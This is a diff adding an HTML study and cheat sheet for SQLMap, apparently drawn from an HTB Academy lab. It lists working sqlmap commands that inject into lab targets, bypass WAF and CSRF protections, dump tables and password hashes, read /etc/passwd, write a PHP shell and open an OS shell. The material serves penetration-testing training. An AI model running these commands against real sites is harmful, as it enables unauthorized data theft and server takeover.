@@ -1,0 +1,386 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SQLMap Essentials – Study & Cheat Sheet</title>
+<style>
+  :root {
+    --bg: #0f1419;
+    --card: #1a2332;
+    --accent: #00d4aa;
+    --accent2: #3d8bfd;
+    --text: #e6edf3;
+    --muted: #8b9cb3;
+    --border: #2d3a4d;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+    background: var(--bg);
+    color: var(--text);
+    line-height: 1.6;
+    padding: 20px;
+  }
+  header {
+    text-align: center;
+    margin-bottom: 30px;
+  }
+  header h1 {
+    font-size: 2.2rem;
+    background: linear-gradient(90deg, var(--accent), var(--accent2));
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    background-clip: text;
+  }
+  header p { color: var(--muted); margin-top: 8px; }
+
+  .nav {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 10px;
+    justify-content: center;
+    margin-bottom: 30px;
+  }
+  .nav button {
+    background: var(--card);
+    color: var(--text);
+    border: 1px solid var(--border);
+    padding: 10px 18px;
+    border-radius: 8px;
+    cursor: pointer;
+    font-size: 0.95rem;
+    transition: all 0.2s;
+  }
+  .nav button:hover { border-color: var(--accent); color: var(--accent); }
+  .nav button.active {
+    background: var(--accent);
+    color: #0f1419;
+    border-color: var(--accent);
+    font-weight: 600;
+  }
+
+  .section {
+    display: none;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 28px;
+    max-width: 1000px;
+    margin: 0 auto;
+  }
+  .section.active { display: block; }
+  .section h2 {
+    color: var(--accent);
+    margin-bottom: 16px;
+    font-size: 1.6rem;
+    border-bottom: 2px solid var(--border);
+    padding-bottom: 8px;
+  }
+  .section h3 {
+    color: var(--accent2);
+    margin: 20px 0 10px;
+    font-size: 1.2rem;
+  }
+  .section p, .section li { margin-bottom: 8px; }
+  .section ul { padding-left: 20px; margin-bottom: 12px; }
+
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 16px 0;
+    font-size: 0.92rem;
+  }
+  th, td {
+    border: 1px solid var(--border);
+    padding: 10px 12px;
+    text-align: left;
+  }
+  th { background: #243044; color: var(--accent); }
+  tr:nth-child(even) { background: rgba(255,255,255,0.03); }
+
+  pre {
+    background: #0d1117;
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 14px;
+    overflow-x: auto;
+    font-family: 'Consolas', 'Monaco', monospace;
+    font-size: 0.88rem;
+    margin: 12px 0;
+    color: #c9d1d9;
+  }
+  code {
+    background: #243044;
+    padding: 2px 6px;
+    border-radius: 4px;
+    font-family: 'Consolas', monospace;
+    font-size: 0.9em;
+  }
+  .tip {
+    background: rgba(0, 212, 170, 0.1);
+    border-left: 4px solid var(--accent);
+    padding: 12px 16px;
+    margin: 16px 0;
+    border-radius: 0 8px 8px 0;
+  }
+  .warning {
+    background: rgba(255, 170, 0, 0.1);
+    border-left: 4px solid #ffaa00;
+    padding: 12px 16px;
+    margin: 16px 0;
+    border-radius: 0 8px 8px 0;
+  }
+  footer {
+    text-align: center;
+    margin-top: 40px;
+    color: var(--muted);
+    font-size: 0.85rem;
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <h1>SQLMap Essentials</h1>
+  <p>Study Sheet & Cheat Sheet • Based on HTB Academy Module</p>
+</header>
+
+<div class="nav" id="nav">
+  <button class="active" onclick="show('requests')">HTTP Requests</button>
+  <button onclick="show('tuning')">Attack Tuning</button>
+  <button onclick="show('enum')">DB Enumeration</button>
+  <button onclick="show('bypass')">Bypassing Protections</button>
+  <button onclick="show('os')">OS Exploitation</button>
+  <button onclick="show('quick')">Quick Reference</button>
+</div>
+
+<!-- ========== HTTP REQUESTS ========== -->
+<div id="requests" class="section active">
+  <h2>Running SQLMap on HTTP Requests</h2>
+  <p>SQLMap needs the request in the same format the application expects. Match what you see in Burp / DevTools.</p>
+
+  <h3>Recognition Cheat Sheet</h3>
+  <table>
+    <tr><th>What you see in Burp</th><th>Type</th><th>SQLMap Option</th></tr>
+    <tr><td><code>?id=1</code> in URL</td><td>GET parameter</td><td><code>-u "http://target/page.php?id=1"</code></td></tr>
+    <tr><td>Body: <code>id=1</code> + form-urlencoded</td><td>POST form</td><td><code>--data="id=1"</code></td></tr>
+    <tr><td><code>Cookie: id=1</code></td><td>Cookie</td><td><code>--cookie="id=1*"</code></td></tr>
+    <tr><td>Body: <code>{"id":1}</code> + JSON</td><td>JSON body</td><td><code>--data='{"id":1}'</code></td></tr>
+    <tr><td>Custom header</td><td>Header</td><td><code>-H "X-Id: 1*"</code></td></tr>
+  </table>
+
+  <div class="tip">The <code>*</code> marker is required for cookies and headers so SQLMap knows where to inject.</div>
+
+  <h3>Examples</h3>
+  <pre># GET
+sqlmap -u "http://target/case1.php?id=1" --batch --dump -T flag1
+
+# POST form
+sqlmap -u "http://target/case2.php" --data="id=1" --batch --dump -T flag2
+
+# Cookie
+sqlmap -u "http://target/case3.php" --cookie="id=1*" --batch --dump -T flag3
+
+# JSON
+sqlmap -u "http://target/case4.php" --data='{"id":1}' --batch --dump -T flag4
+
+# Full request file (best for complex requests)
+sqlmap -r request.txt --batch --dump -T flag</pre>
+
+  <div class="tip"><strong>Pro tip:</strong> In Burp, right-click → “Copy to file” and feed it to <code>-r</code>. Or use “Copy as cURL” and change <code>curl</code> to <code>sqlmap</code>.</div>
+</div>
+
+<!-- ========== ATTACK TUNING ========== -->
+<div id="tuning" class="section">
+  <h2>Attack Tuning</h2>
+  <p>When the default run fails, these options help SQLMap detect harder injections.</p>
+
+  <h3>Core Options</h3>
+  <table>
+    <tr><th>Option</th><th>Range</th><th>What it does</th></tr>
+    <tr><td><code>--level</code></td><td>1–5 (default 1)</td><td>More boundaries + payloads (higher = slower, more thorough)</td></tr>
+    <tr><td><code>--risk</code></td><td>1–3 (default 1)</td><td>Riskier payloads (especially OR-based). Raise for login-style pages</td></tr>
+    <tr><td><code>--prefix</code> / <code>--suffix</code></td><td>string</td><td>Manually wrap every payload (non-standard SQL syntax)</td></tr>
+    <tr><td><code>--technique</code></td><td>B,E,U,S,T,Q</td><td>Force specific techniques (B=boolean, E=error, U=UNION, S=stacked, T=time)</td></tr>
+    <tr><td><code>--string</code></td><td>text</td><td>String that appears only in TRUE responses</td></tr>
+    <tr><td><code>--union-cols</code></td><td>number</td><td>Exact column count for UNION</td></tr>
+    <tr><td><code>--no-cast</code> / <code>--hex</code></td><td>—</td><td>Fix retrieval problems</td></tr>
+  </table>
+
+  <h3>Escalation Ladder</h3>
+  <ol>
+    <li>Default run</li>
+    <li><code>--level=3 --risk=2</code></li>
+    <li><code>--level=5 --risk=3</code></li>
+    <li>Add <code>--technique=BEU</code> (or specific one)</li>
+    <li>Set <code>--prefix</code> / <code>--suffix</code> if you can guess the SQL</li>
+    <li>For UNION: <code>--union-cols=N --no-cast</code></li>
+  </ol>
+
+  <h3>Lab Examples</h3>
+  <pre># Case 5 – OR SQLi (needs higher risk)
+sqlmap -u "http://target/case5.php?id=1" --risk=3 --level=2 --technique=B --string="Rice" --batch --dump -T flag5
+
+# Case 6 – Non-standard boundaries (backtick + parenthesis)
+sqlmap -u "http://target/case6.php?col=id" --prefix='`)' --suffix="-- -" --level=5 --risk=3 --batch --dump -T flag6
+
+# Case 7 – UNION adjustments
+sqlmap -u "http://target/case7.php?id=1" --technique=U --union-cols=5 --no-cast --batch --dump -T flag7</pre>
+
+  <div class="warning">Higher <code>--level</code> and <code>--risk</code> make the scan much slower. Only raise them when the default fails.</div>
+</div>
+
+<!-- ========== DB ENUMERATION ========== -->
+<div id="enum" class="section">
+  <h2>Database Enumeration</h2>
+  <p>After confirming the injection, use these switches to pull data.</p>
+
+  <h3>Basic Enumeration</h3>
+  <table>
+    <tr><th>Goal</th><th>Switch</th></tr>
+    <tr><td>Banner / version</td><td><code>--banner</code></td></tr>
+    <tr><td>Current DB user</td><td><code>--current-user</code></td></tr>
+    <tr><td>Current database</td><td><code>--current-db</code></td></tr>
+    <tr><td>Is user DBA?</td><td><code>--is-dba</code></td></tr>
+    <tr><td>List databases</td><td><code>--dbs</code></td></tr>
+    <tr><td>List tables</td><td><code>--tables -D testdb</code></td></tr>
+    <tr><td>Dump table</td><td><code>--dump -T flag1 -D testdb</code></td></tr>
+    <tr><td>Dump specific columns</td><td><code>--dump -T users -C name,password</code></td></tr>
+    <tr><td>Dump with condition</td><td><code>--where="name LIKE 'f%'"</code></td></tr>
+  </table>
+
+  <h3>Advanced</h3>
+  <pre># Full schema
+sqlmap -u "..." --schema
+
+# Search for tables/columns
+sqlmap -u "..." --search -T user
+sqlmap -u "..." --search -C pass
+
+# Dump + auto-crack hashes
+sqlmap -u "..." --dump -T users -D testdb
+
+# DBMS user password hashes
+sqlmap -u "..." --passwords --batch</pre>
+
+  <div class="tip">SQLMap automatically recognizes common hash formats and offers to crack them with its built-in wordlist.</div>
+</div>
+
+<!-- ========== BYPASSING PROTECTIONS ========== -->
+<div id="bypass" class="section">
+  <h2>Bypassing Web Application Protections</h2>
+
+  <table>
+    <tr><th>Protection</th><th>SQLMap Option</th><th>Example</th></tr>
+    <tr><td>Anti-CSRF token</td><td><code>--csrf-token=NAME</code></td><td><code>--csrf-token="t0ken"</code></td></tr>
+    <tr><td>Unique value required</td><td><code>--randomize=PARAM</code></td><td><code>--randomize=uid</code></td></tr>
+    <tr><td>Calculated value (hash)</td><td><code>--eval="python"</code></td><td><code>--eval="import hashlib; h=hashlib.md5(id.encode()).hexdigest()"</code></td></tr>
+    <tr><td>User-Agent blocked</td><td><code>--random-agent</code></td><td></td></tr>
+    <tr><td>WAF / character filters</td><td><code>--tamper=SCRIPT</code></td><td><code>--tamper=between</code></td></tr>
+    <tr><td>IP blocked</td><td><code>--proxy</code> / <code>--tor</code></td><td><code>--proxy="socks4://..."</code></td></tr>
+    <tr><td>Skip WAF detection</td><td><code>--skip-waf</code></td><td></td></tr>
+  </table>
+
+  <h3>Popular Tamper Scripts</h3>
+  <table>
+    <tr><th>Script</th><th>What it does</th></tr>
+    <tr><td><code>between</code></td><td>Replaces <code>></code> with <code>NOT BETWEEN 0 AND</code> and <code>=</code> with <code>BETWEEN</code></td></tr>
+    <tr><td><code>space2comment</code></td><td>Replaces spaces with <code>/**/</code></td></tr>
+    <tr><td><code>randomcase</code></td><td>Randomizes keyword case (<code>SELECT</code> → <code>SeLeCt</code>)</td></tr>
+    <tr><td><code>charencode</code></td><td>URL-encodes characters</td></tr>
+    <tr><td><code>space2plus</code></td><td>Replaces spaces with <code>+</code></td></tr>
+  </table>
+  <pre>sqlmap --list-tampers   # see all available tampers</pre>
+
+  <h3>Lab Examples</h3>
+  <pre># Case 8 – Anti-CSRF (token named t0ken)
+sqlmap -u "http://target/case8.php" --data="id=1&t0ken=dummy" --csrf-token="t0ken" --batch --dump -T flag8
+
+# Case 9 – Unique uid
+sqlmap -u "http://target/case9.php?id=1&uid=123" --randomize=uid --batch --dump -T flag9
+
+# Case 11 – Filters < and >
+sqlmap -u "http://target/case11.php?id=1" --tamper=between --batch --dump -T flag11</pre>
+</div>
+
+<!-- ========== OS EXPLOITATION ========== -->
+<div id="os" class="section">
+  <h2>OS Exploitation</h2>
+  <p>Requires FILE privilege (or DBA). Check first with <code>--is-dba</code>.</p>
+
+  <table>
+    <tr><th>Goal</th><th>Option</th></tr>
+    <tr><td>Check DBA rights</td><td><code>--is-dba</code></td></tr>
+    <tr><td>Read a file</td><td><code>--file-read="/etc/passwd"</code></td></tr>
+    <tr><td>Write a file</td><td><code>--file-write="shell.php" --file-dest="/var/www/html/shell.php"</code></td></tr>
+    <tr><td>Interactive OS shell</td><td><code>--os-shell</code></td></tr>
+    <tr><td>Run one command</td><td><code>--os-cmd="id"</code></td></tr>
+  </table>
+
+  <pre># Read the flag file
+sqlmap -u "http://target/?id=1" --batch --file-read="/var/www/html/flag.txt"
+
+# Get OS shell (error-based often works better)
+sqlmap -u "http://target/?id=1" --batch --os-shell --technique=E
+
+# Or non-interactive
+sqlmap -u "http://target/?id=1" --batch --os-cmd="cat /flag.txt" --technique=E</pre>
+
+  <div class="warning">File write and OS shell usually need DBA privileges and a writable web root. Modern setups often disable this.</div>
+</div>
+
+<!-- ========== QUICK REFERENCE ========== -->
+<div id="quick" class="section">
+  <h2>Quick Reference</h2>
+
+  <h3>Decision Flow</h3>
+  <pre>Default failed?
+├─ OR / login style?          → raise --risk
+├─ Weird SQL syntax?          → raise --level or set --prefix/--suffix
+├─ Only one technique works?  → --technique=...
+├─ UNION almost works?        → --union-cols / --no-cast / --hex
+├─ Page is noisy?             → --string / --text-only
+├─ CSRF token present?        → --csrf-token=NAME
+├─ Unique value required?     → --randomize=PARAM
+├─ Character filters (< >)?   → --tamper=between
+└─ User-Agent blocked?        → --random-agent</pre>
+
+  <h3>Skills Assessment Pattern</h3>
+  <p>Look for the “Add to Cart” button → POST to <code>action.php</code> with JSON <code>{"id":1}</code>.</p>
+  <pre>sqlmap -u "http://TARGET/action.php" --data='{"id":1}' \
+  --batch --level=5 --risk=3 \
+  --random-agent --tamper=between \
+  --technique=T \
+  --dump -T final_flag -D production</pre>
+
+  <h3>Useful Flags to Remember</h3>
+  <table>
+    <tr><th>Flag</th><th>Purpose</th></tr>
+    <tr><td><code>--batch</code></td><td>Never ask questions (use defaults)</td></tr>
+    <tr><td><code>--threads=5</code></td><td>Speed up retrieval</td></tr>
+    <tr><td><code>--fresh-queries</code></td><td>Ignore cached session</td></tr>
+    <tr><td><code>-v 3</code></td><td>Show payloads being tested</td></tr>
+    <tr><td><code>--dbms=mysql</code></td><td>Force DBMS (speeds up)</td></tr>
+    <tr><td><code>-C content</code></td><td>Only dump specific column</td></tr>
+    <tr><td><code>--exclude-sysdbs</code></td><td>Skip system databases</td></tr>
+  </table>
+
+  <div class="tip">Always start simple. Only add tuning options when the default run fails. Read SQLMap’s warnings — they often tell you exactly what to try next.</div>
+</div>
+
+<footer>
+  SQLMap Essentials Study Sheet • Generated from HTB Academy lab walkthrough
+</footer>
+
+<script>
+function show(id) {
+  document.querySelectorAll('.section').forEach(s => s.classList.remove('active'));
+  document.querySelectorAll('.nav button').forEach(b => b.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+  event.target.classList.add('active');
+}
+</script>
+
+</body>
+</html>
